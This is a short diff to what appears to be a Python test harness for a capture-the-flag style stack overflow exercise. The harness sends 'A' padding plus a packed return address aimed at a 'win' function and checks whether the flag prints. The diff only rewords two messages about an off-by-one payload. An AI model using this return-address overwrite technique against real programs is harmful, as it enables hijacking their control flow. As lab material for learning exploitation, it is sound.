@@ -132,9 +132,9 @@ def main():
 
     # --- the part that makes it a habit rather than a trick ---
     rc, out = run(b"A" * (offset - 1) + struct.pack("<Q", win))
-    print("  one byte short: %d bytes of padding, exit %d, flag printed: %s"
+    print("  one byte early: %d bytes of padding, exit %d, flag printed: %s"
           % (offset - 1, rc, FLAG_TEXT in out))
-    check("one byte short of the saved frame pointer is a crash, not a win",
+    check("address one byte early: ret reads a shifted address, misses win",
           FLAG_TEXT not in out)
 
     rc, out = run(b"A" * offset + struct.pack("<Q", win + 1))
